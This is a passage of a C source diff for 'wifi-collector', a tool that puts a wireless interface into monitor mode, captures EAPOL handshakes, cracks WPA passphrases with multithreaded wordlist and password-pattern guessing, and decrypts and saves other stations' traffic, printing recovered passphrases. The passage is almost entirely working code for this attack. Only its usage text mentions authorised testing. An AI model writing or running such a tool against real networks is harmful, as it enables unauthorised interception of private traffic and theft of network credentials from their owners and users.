+                            memcpy(jb.anonce,hs->anonce,32); memcpy(jb.snonce,hs->snonce,32);
+                            memcpy(jb.mic,hs->mic,16);
+                            jb.miclen = hs->mic_len<sizeof(jb.micframe)?hs->mic_len:sizeof(jb.micframe);
+                            memcpy(jb.micframe,hs->mic_frame,jb.miclen);
+                            jb.ver=hs->ver; jb.akm=nt->akm;
+                            memcpy(jb.ssid,nt->ssid,32); jb.ssid_len=nt->ssid_len;
+                            enqueue=1;
+                        }
+                    }
+                }
+            }
+            pthread_mutex_unlock(&g_lock);
+            if (just) alert_set("EAPOL 4-way handshake  \"%s\" (%s)  STA %02x:%02x:%02x:%02x:%02x:%02x",
+                                ss[0]?ss:"<hidden>", bs, sta[0],sta[1],sta[2],sta[3],sta[4],sta[5]);
+            if (keyed) alert_set("KEYED \"%s\" from stored PMK (no crack needed)", ss[0]?ss:"<hidden>");
+            if (enqueue) enqueue_crack(&jb);
+        }
+        return;                                          /* EAPOL not written to output */
+    }
+
+    if (!h.protected_) return;                           /* unencrypted data: skip */
+
+    /* protected data: count, then decrypt or buffer for retro-decryption */
+    uint8_t bssid[6], sta[6]; dot11_bssid_sta(&h, bssid, sta);
+    int cracked=0;
+    pthread_mutex_lock(&g_lock);
+    net_t *nt=net_get(bssid);
+    if (nt){ nt->data_frames++; nt->enc_frames++; nt->last_seen=time(NULL); cracked=nt->cracked; }
+    pthread_mutex_unlock(&g_lock);
+
+    if (!decode_protected(pkt, caplen, linktype, ts_sec, ts_frac) && !cracked)
+        backlog_add(bssid, pkt, caplen, linktype, ts_sec, ts_frac);
+}
+
+/* ================================================================== */
+/* frame ring (capture -> processor)                                  */
+/* ================================================================== */
+#define RING 8192
+#define FRMAX 4096
+typedef struct { uint8_t data[FRMAX]; uint32_t len; int linktype; uint64_t ts_sec, ts_frac; } slot_t;
+static slot_t ring[RING];
+static int r_head, r_tail, r_count;
+static pthread_mutex_t r_lock = PTHREAD_MUTEX_INITIALIZER;
+static pthread_cond_t  r_ne = PTHREAD_COND_INITIALIZER, r_nf = PTHREAD_COND_INITIALIZER;
+static int capture_done;
+
+static void ring_push(const uint8_t *d, uint32_t len, int lt, uint64_t s, uint64_t f, int block)
+{
+    if (len > FRMAX) len = FRMAX;
+    pthread_mutex_lock(&r_lock);
+    if (r_count == RING) {
+        if (!block) { atomic_fetch_add(&st_dropped,1); pthread_mutex_unlock(&r_lock); return; }
+        while (r_count == RING && !g_quit) pthread_cond_wait(&r_nf, &r_lock);
+    }
+    slot_t *s0=&ring[r_tail];
+    memcpy(s0->data,d,len); s0->len=len; s0->linktype=lt; s0->ts_sec=s; s0->ts_frac=f;
+    r_tail=(r_tail+1)%RING; r_count++;
+    pthread_cond_signal(&r_ne);
+    pthread_mutex_unlock(&r_lock);
+}
+static void *processor(void *arg)
+{
+    (void)arg;
+    for (;;) {
+        pthread_mutex_lock(&r_lock);
+        while (r_count==0 && !capture_done) pthread_cond_wait(&r_ne,&r_lock);
+        if (r_count==0 && capture_done) { pthread_mutex_unlock(&r_lock); break; }
+        slot_t s = ring[r_head]; r_head=(r_head+1)%RING; r_count--;
+        pthread_cond_signal(&r_nf);
+        pthread_mutex_unlock(&r_lock);
+        process_frame(s.data, s.len, s.linktype, s.ts_sec, s.ts_frac);
+        if (atomic_exchange(&keys_changed, 0)) drain_backlog();
+    }
+    if (atomic_exchange(&keys_changed, 0)) drain_backlog();  /* final sweep */
+    if (out_fp) fflush(out_fp);
+    return NULL;
+}
+
+/* ================================================================== */
+/* capture sources                                                    */
+/* ================================================================== */
+static int arphrd_to_dlt(int hatype)
+{
+#ifdef ARPHRD_IEEE80211_RADIOTAP
+    if (hatype == ARPHRD_IEEE80211_RADIOTAP) return DLT_RADIOTAP;
+#endif
+#ifdef ARPHRD_IEEE80211_PRISM
+    if (hatype == ARPHRD_IEEE80211_PRISM) return DLT_PRISM;
+#endif
+#ifdef ARPHRD_IEEE80211
+    if (hatype == ARPHRD_IEEE80211) return DLT_IEEE802_11;
+#endif
+    return DLT_RADIOTAP;
+}
+
+static void *capture_live(void *arg)
+{
+    (void)arg;
+#ifdef __linux__
+    int fd = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
+    if (fd < 0) { log_add("socket(AF_PACKET) failed: %s (need root/CAP_NET_RAW)", strerror(errno)); g_quit=1; goto done; }
+    unsigned ifidx = if_nametoindex(opt.iface);
+    if (!ifidx) { log_add("interface %s not found", opt.iface); g_quit=1; close(fd); goto done; }
+    struct sockaddr_ll sll; memset(&sll,0,sizeof(sll));
+    sll.sll_family=AF_PACKET; sll.sll_protocol=htons(ETH_P_ALL); sll.sll_ifindex=(int)ifidx;
+    if (bind(fd,(struct sockaddr*)&sll,sizeof(sll))<0){ log_add("bind failed: %s",strerror(errno)); g_quit=1; close(fd); goto done; }
+    out_linktype = DLT_RADIOTAP;
+    log_add("capturing on %s", opt.iface);
+    uint8_t buf[FRMAX];
+    while (!g_quit) {
+        struct sockaddr_ll from; socklen_t fl=sizeof(from);
+        ssize_t n=recvfrom(fd,buf,sizeof(buf),0,(struct sockaddr*)&from,&fl);
+        if (n<=0){ if(errno==EINTR) continue; break; }
+        out_linktype = arphrd_to_dlt(from.sll_hatype);
+        struct timespec ts; clock_gettime(CLOCK_REALTIME,&ts);
+        ring_push(buf,(uint32_t)n,out_linktype,(uint64_t)ts.tv_sec,(uint64_t)(ts.tv_nsec/1000),0);
+    }
+    close(fd);
+done:;
+#else
+    log_add("live capture not supported on this platform");
+    g_quit=1;
+#endif
+    pthread_mutex_lock(&r_lock); capture_done=1; pthread_cond_broadcast(&r_ne); pthread_mutex_unlock(&r_lock);
+    return NULL;
+}
+
+/* minimal classic-pcap replay (for testing the pipeline offline) */
+static void *capture_replay(void *arg)
+{
+    (void)arg;
+    FILE *f=fopen(opt.replay,"rb");
+    if (!f){ log_add("cannot open %s: %s",opt.replay,strerror(errno)); g_quit=1; goto done; }
+    uint8_t gh[24];
+    if (fread(gh,1,24,f)!=24){ log_add("short pcap header"); fclose(f); g_quit=1; goto done; }
+    uint32_t magic=rd32le(gh); int swapped=0, nano=0;
+    if (magic==0xa1b2c3d4){} else if(magic==0xa1b23c4d){nano=1;}
+    else if(magic==0xd4c3b2a1){swapped=1;} else if(magic==0x4d3cb2a1){swapped=1;nano=1;}
+    else { log_add("replay supports classic pcap only"); fclose(f); g_quit=1; goto done; }
+    int lt = swapped?(int)rd32be(gh+20):(int)rd32le(gh+20);
+    out_linktype=lt; (void)nano;
+    log_add("replaying %s (linktype %d)", opt.replay, lt);
+    uint8_t rh[16], buf[FRMAX];
+    uint64_t prev_sec=0, prev_frac=0; int first=1;
+    while (!g_quit && fread(rh,1,16,f)==16) {
+        uint32_t s,fr,cl;
+        if (swapped){s=rd32be(rh);fr=rd32be(rh+4);cl=rd32be(rh+8);}
+        else {s=rd32le(rh);fr=rd32le(rh+4);cl=rd32le(rh+8);}
+        if (cl>FRMAX){ fseek(f,cl,SEEK_CUR); continue; }
+        if (fread(buf,1,cl,f)!=cl) break;
+        if (opt.replay_speed>0 && !first) {
+            long us=((long)s-(long)prev_sec)*1000000 + ((long)fr-(long)prev_frac);
+            if (us>0){ struct timespec t={us/1000000/ (long)(opt.replay_speed), (us%1000000)*1000/(long)(opt.replay_speed? (long)opt.replay_speed:1)}; nanosleep(&t,NULL);} }
+        prev_sec=s; prev_frac=fr; first=0;
+        ring_push(buf,cl,lt,s,fr,1);
+    }
+    fclose(f);
+done:
+    pthread_mutex_lock(&r_lock); capture_done=1; pthread_cond_broadcast(&r_ne); pthread_mutex_unlock(&r_lock);
+    return NULL;
+}
+
+/* ================================================================== */
+/* TUI                                                                */
+/* ================================================================== */
+static struct termios tio_saved; static int tui_active;
+static void tui_start(void){ struct termios t; if(tcgetattr(0,&t)==0){tio_saved=t; t.c_lflag&=~(ICANON|ECHO); tcsetattr(0,TCSANOW,&t);} printf("\x1b[?1049h\x1b[?25l"); tui_active=1; }
+static void tui_stop(void){ if(!tui_active)return; printf("\x1b[?25h\x1b[?1049l"); fflush(stdout); tcsetattr(0,TCSANOW,&tio_saved); tui_active=0; }
+
+static void fmt_dur(long s,char*o){ long h=s/3600,m=(s/60)%60,ss=s%60; sprintf(o,"%ld:%02ld:%02ld",h,m,ss); }
+
+static void tui_render(void)
+{
+    struct winsize ws; int rows=24,cols=80;
+    if (ioctl(1,TIOCGWINSZ,&ws)==0 && ws.ws_row) { rows=ws.ws_row; cols=ws.ws_col; }
+    if (cols>200) cols=200;
+    char out[1<<16]; int o=0;
+    o+=sprintf(out+o,"\x1b[H");
+    long elapsed=(long)(time(NULL)-start_time); char dur[32]; fmt_dur(elapsed,dur);
+    unsigned long long cap=atomic_load(&st_captured),drop=atomic_load(&st_dropped),
+        dec=atomic_load(&st_decrypted),wr=atomic_load(&st_written),tried=atomic_load(&crack_tried_total);
+    double rate = elapsed>0 ? (double)tried/elapsed : 0;
+
+    o+=sprintf(out+o,"\x1b[1;36m wifi-collector \x1b[0m  src=%s  up %s  frames=%llu drop=%llu  decrypted=%llu written=%llu\x1b[K\n",
+               opt.iface?opt.iface:opt.replay?opt.replay:"-", dur, cap, drop, dec, wr);
+
+    pthread_mutex_lock(&g_lock);
+    /* alert banner */
+    if (alert_line[0]) {
+        int fresh=(time(NULL)-alert_time)<8;
+        o+=sprintf(out+o,"%s %s\x1b[0m\x1b[K\n", fresh?"\x1b[1;33;41m":"\x1b[33m", alert_line);
+    } else o+=sprintf(out+o,"\x1b[K\n");
+
+    o+=sprintf(out+o,"\x1b[1m crack:\x1b[0m %s   tried=%llu  (%.0f/s)  threads=%d  wordfiles=%d\x1b[K\n",
+               current.active?"running":"idle", tried, rate, opt.threads, g_nwordfiles);
+
+    o+=sprintf(out+o,"\x1b[7m %-17s %-20s %-5s %-4s %-3s %8s %8s %8s \x1b[0m\x1b[K\n",
+               "BSSID","SSID","CIPH","HS","KEY","BEACON","ENC","DEC");
+    int table_rows = rows - 10; if (table_rows<3) table_rows=3;
+    int shown=0;
+    for (int i=0;i<n_nets && shown<table_rows;i++) {
+        char bs[18],ss[40]; macfmt(nets[i].bssid,bs); ssidfmt(nets[i].ssid,nets[i].ssid_len,ss);
+        const char *ci = nets[i].sae?"SAE":nets[i].pairwise==4?"CCMP":nets[i].pairwise==2?"TKIP":"?";
+        /* colour codes must sit OUTSIDE the width field, else printf counts the
+         * invisible escape bytes toward the column width and misaligns it. */
+        const char *kcol, *ktxt;
+        if (nets[i].cracked)              { kcol="\x1b[32m"; ktxt="YES"; }
+        else if (nets[i].crack_exhausted) { kcol="\x1b[31m"; ktxt="NO!"; }
+        else if (nets[i].have_hs)         { kcol="\x1b[33m"; ktxt="..."; }
+        else                              { kcol="";         ktxt="-";   }
+        o+=sprintf(out+o," %-17s %-20.20s %-5s %-4s %s%-3s\x1b[0m %8llu %8llu %8llu \x1b[K\n",
+                   bs, ss[0]?ss:"<hidden>", ci, nets[i].have_hs?"yes":"-", kcol, ktxt,
+                   (unsigned long long)nets[i].beacons,(unsigned long long)nets[i].enc_frames,(unsigned long long)nets[i].dec_frames);
+        shown++;
+    }
+    o+=sprintf(out+o,"\x1b[K\n\x1b[1m recent:\x1b[0m\x1b[K\n");
+    int logrows = rows - 10 - shown - 2; if (logrows<1) logrows=1; if (logrows>8) logrows=8;
+    for (int i=0;i<logrows;i++) {
+        int idx = log_head-1-i; if (idx<0) idx+=MAXLOG;
+        if (i>=log_count) { o+=sprintf(out+o,"\x1b[K\n"); continue; }
+        o+=sprintf(out+o,"  %-.*s\x1b[K\n", cols-4, logbuf[idx]);
+    }
+    pthread_mutex_unlock(&g_lock);
+    o+=sprintf(out+o,"\x1b[K\n\x1b[2m q quit \xC2\xB7 output: %s\x1b[0m\x1b[J", out_path[0]?out_path:"(none yet)");
+    (void)!write(1,out,o);
+}
+
+/* ================================================================== */
+/* setup helpers                                                      */
+/* ================================================================== */
+static int cmpstr(const void*a,const void*b){return strcmp(*(const char**)a,*(const char**)b);}
+static void load_wordfiles(void)
+{
+    if (!opt.wordlist_dir) return;
+    DIR *d=opendir(opt.wordlist_dir);
+    if (!d){ log_add("wordlist dir %s: %s",opt.wordlist_dir,strerror(errno)); return; }
+    struct dirent *de; int cap=16; g_wordfiles=malloc(sizeof(char*)*cap);
+    while ((de=readdir(d))) {
+        if (de->d_name[0]=='.') continue;
+        char p[4096]; snprintf(p,sizeof(p),"%s/%s",opt.wordlist_dir,de->d_name);
+        struct stat stt; if(stat(p,&stt)!=0||!S_ISREG(stt.st_mode)) continue;
+        if (g_nwordfiles>=cap){cap*=2;g_wordfiles=realloc(g_wordfiles,sizeof(char*)*cap);}
+        g_wordfiles[g_nwordfiles++]=strdup(p);
+    }
+    closedir(d);
+    qsort(g_wordfiles,g_nwordfiles,sizeof(char*),cmpstr);
+    log_add("loaded %d wordlist file(s) from %s", g_nwordfiles, opt.wordlist_dir);
+}
+static void seed_from_store(void)
+{
+    for (uint32_t i=0;i<store.n_pmk && n_kpmks<512;i++){
+        memcpy(kpmks[n_kpmks].ssid,store.pmk[i].ssid,store.pmk[i].ssid_len);
+        kpmks[n_kpmks].ssid_len=store.pmk[i].ssid_len;
+        memcpy(kpmks[n_kpmks].pmk,store.pmk[i].pmk,32);
+        kpmks[n_kpmks].akm=store.pmk[i].akm; n_kpmks++;
+    }
+    for (uint32_t i=0;i<store.n_ptk;i++) add_ukey(store.ptk[i].bssid,store.ptk[i].sta,store.ptk[i].akm,store.ptk[i].cipher?store.ptk[i].cipher:WD_CIPHER_CCMP,store.ptk[i].tk);
+    for (uint32_t i=0;i<store.n_gtk;i++) add_gkey(store.gtk[i].bssid,store.gtk[i].key_idx,store.gtk[i].cipher,store.gtk[i].gtk,store.gtk[i].gtk_len);
+    if (store.n_pmk||store.n_ptk) log_add("store: %u PMK, %u PTK, %u GTK preloaded",store.n_pmk,store.n_ptk,store.n_gtk);
+}
+
+static void on_sig(int s){ (void)s; g_quit=1;
+    pthread_cond_broadcast(&r_ne); pthread_cond_broadcast(&r_nf); pthread_cond_broadcast(&crack_cond); }
+
+static void usage(FILE*o){ fprintf(o,
+"wifi-collector - live WLAN collector, handshake alerting, key recovery, TUI\n\n"
+"Usage: wifi-collector -i <iface>   [options]     (live monitor-mode capture)\n"
+"       wifi-collector -r <pcap>    [options]     (replay a capture, for testing)\n\n"
+"  -L, --list-interfaces   show Wi-Fi interfaces and the bands/channels they\n"
+"                   support (via nl80211), then exit\n"
+"  -i IFACE         monitor-mode interface to capture from (needs CAP_NET_RAW)\n"
+"  -r FILE          replay a classic pcap instead of live capture\n"
+"  -W DIR           directory of password wordlist files\n"
+"  -w DIR           output directory for decrypted pcaps (default wifi-captures)\n"
+"      --rotate S   rotate the output pcap every S seconds (default 3600)\n"
+"      --patterns-only   only try the built-in common-password patterns\n"
+"      --no-patterns     skip the built-in patterns, use wordlists only\n"
+"      --store PATH / --no-store   shared key store (default ~/.wifi-decrypt/keystore)\n"
+"  -j N             cracker threads (default: all cores)\n"
+"      --no-tui     plain line log instead of the full-screen TUI\n"
+"      --speed X    replay at ~X times the original timing (default: as fast as possible)\n"
+"\n"
+"The interface is switched to monitor mode automatically and restored on exit\n"
+"(needs root / CAP_NET_ADMIN). Run './wifi-collector -L' to find an interface.\n"
+"Use only on networks you are authorised to test.\n"); }
+
+int main(int argc, char **argv)
+{
+    for (int i=1;i<argc;i++){ const char*a=argv[i];
+        #define NX() (++i<argc?argv[i]:(fprintf(stderr,"missing arg for %s\n",a),exit(2),(char*)0))
+        if(!strcmp(a,"-i")) opt.iface=NX();
+        else if(!strcmp(a,"-r")||!strcmp(a,"--replay")) opt.replay=NX();
+        else if(!strcmp(a,"-W")||!strcmp(a,"--wordlists")) opt.wordlist_dir=NX();
+        else if(!strcmp(a,"-w")||!strcmp(a,"--out")) opt.outdir=NX();
+        else if(!strcmp(a,"--rotate")) opt.rotate_secs=atoi(NX());
+        else if(!strcmp(a,"--patterns-only")) opt.patterns_only=1;
+        else if(!strcmp(a,"--no-patterns")) opt.no_patterns=1;
+        else if(!strcmp(a,"--store")) opt.store_path=NX();
+        else if(!strcmp(a,"--no-store")) opt.use_store=0;
+        else if(!strcmp(a,"-j")||!strcmp(a,"--threads")) opt.threads=atoi(NX());
+        else if(a[0]=='-'&&a[1]=='j'&&a[2]) opt.threads=atoi(a+2);   /* -jN */
+        else if(!strcmp(a,"--no-tui")) opt.no_tui=1;
+        else if(!strcmp(a,"--speed")) opt.replay_speed=atof(NX());
+        else if(!strcmp(a,"-L")||!strcmp(a,"--list-interfaces")) return wifi_list_interfaces()==0?0:1;
+        else if(!strcmp(a,"-h")||!strcmp(a,"--help")){ usage(stdout); return 0; }
+        else { fprintf(stderr,"unknown/invalid arg: %s\n",a); usage(stderr); return 2; }
+        #undef NX
+    }
+    if (!opt.iface && !opt.replay){ usage(stderr); return 2; }
+    if (opt.threads<=0){ long n=sysconf(_SC_NPROCESSORS_ONLN); opt.threads=n>0?(int)n:1; }
+    start_time=time(NULL);
+
+    wd_store_init(&store, opt.store_path, opt.use_store);
+    wd_store_load(&store);
+    seed_from_store();
+    load_wordfiles();
+    if (!opt.wordlist_dir && !opt.patterns_only)
+        log_add("no -W wordlist dir: only built-in patterns will be tried");
+
+    signal(SIGINT,on_sig); signal(SIGTERM,on_sig); signal(SIGPIPE,SIG_IGN);
+
+    /* Put the interface into monitor mode ourselves (live capture only), and
+     * remember to restore it on exit if it wasn't already in monitor mode. */
+    int mon_changed = 0, mon_saved = -1;
+    if (opt.iface && !opt.replay) {
+        int rc = wifi_enter_monitor(opt.iface, &mon_changed, &mon_saved);
+        if (rc != 0)
+            log_add("WARN: could not set %s to monitor mode (need root?) - "
+                    "capturing as-is", opt.iface);
+        else if (mon_changed)
+            log_add("set %s to monitor mode (will restore on exit)", opt.iface);
+        else
+            log_add("%s already in monitor mode", opt.iface);
+    }
+
+    /* threads: 1 capture + 1 processor + N crackers (+ TUI on main) */
+    pthread_t cap_th, proc_th, *crk=malloc(sizeof(pthread_t)*opt.threads);
+    pthread_create(&proc_th,NULL,processor,NULL);
+    for (int i=0;i<opt.threads;i++) pthread_create(&crk[i],NULL,crack_worker,NULL);
+    pthread_create(&cap_th,NULL, opt.replay?capture_replay:capture_live, NULL);
+
+    if (!opt.no_tui) tui_start();
+    /* main loop: render TUI + poll 'q' */
+    while (!g_quit) {
+        if (!opt.no_tui) {
+            tui_render();
+            struct pollfd pfd={0,POLLIN,0};
+            if (poll(&pfd,1,250)>0 && (pfd.revents&POLLIN)) { char c; if(read(0,&c,1)==1 && (c=='q'||c=='Q')) g_quit=1; }
+        } else {
+            struct timespec t={0,250*1000000}; nanosleep(&t,NULL);
+        }
+        /* periodic store save */
+        static time_t last_save; time_t now=time(NULL);
+        if (now-last_save>=30){ last_save=now; pthread_mutex_lock(&g_lock); wd_store_save(&store,0); pthread_mutex_unlock(&g_lock); }
+        /* exit when replay finished, ring drained, and cracking settled */
+        if (opt.replay && capture_done) {
+            pthread_mutex_lock(&r_lock); int empty=(r_count==0); pthread_mutex_unlock(&r_lock);
+            pthread_mutex_lock(&crack_lock); int idle=(!current.active && cq_count==0); pthread_mutex_unlock(&crack_lock);
+            if (empty && idle) break;
+        }
+    }
+    g_quit=1;
+    on_sig(0);
+    pthread_join(cap_th,NULL);
+    pthread_mutex_lock(&r_lock); capture_done=1; pthread_cond_broadcast(&r_ne); pthread_mutex_unlock(&r_lock);
+    pthread_join(proc_th,NULL);
+    for (int i=0;i<opt.threads;i++) pthread_join(crk[i],NULL);
+
+    drain_backlog();            /* single-threaded now: flush frames a late crack unlocked */
+
+    if (!opt.no_tui) tui_stop();
+    if (out_fp) fclose(out_fp);
+
+    /* restore the interface to its previous mode if we changed it */
+    if (mon_changed) {
+        if (wifi_restore_iftype(opt.iface, mon_saved) == 0)
+            fprintf(stderr, "restored %s to its previous mode\n", opt.iface);
+        else
+            fprintf(stderr, "WARN: could not restore %s (left in monitor mode)\n", opt.iface);
+    }
+    pthread_mutex_lock(&g_lock); wd_store_cleanup(&store,90,4); wd_store_save(&store,0); pthread_mutex_unlock(&g_lock);
+
+    /* final summary to stdout */
+    printf("\n== wifi-collector summary ==\n");
+    printf("frames captured: %llu (dropped %llu)\n",(unsigned long long)atomic_load(&st_captured),(unsigned long long)atomic_load(&st_dropped));
+    printf("decrypted frames written: %llu\n",(unsigned long long)atomic_load(&st_written));
+    printf("candidates tried: %llu\n",(unsigned long long)atomic_load(&crack_tried_total));
+    for (int i=0;i<n_nets;i++){ char bs[18],ss[40]; macfmt(nets[i].bssid,bs); ssidfmt(nets[i].ssid,nets[i].ssid_len,ss);
+        printf("  %s \"%s\"  %s%s  dec=%llu\n", bs, ss[0]?ss:"<hidden>",
+               nets[i].cracked?"CRACKED":nets[i].have_hs?"handshake":"seen",
+               nets[i].cracked&&nets[i].pass[0]?nets[i].pass:"", (unsigned long long)nets[i].dec_frames);
+        if (nets[i].cracked&&nets[i].pass[0]) printf("      passphrase: %s\n", nets[i].pass);
+    }
+    free(crk);
+    wd_store_free(&store);
+    return 0;
+}
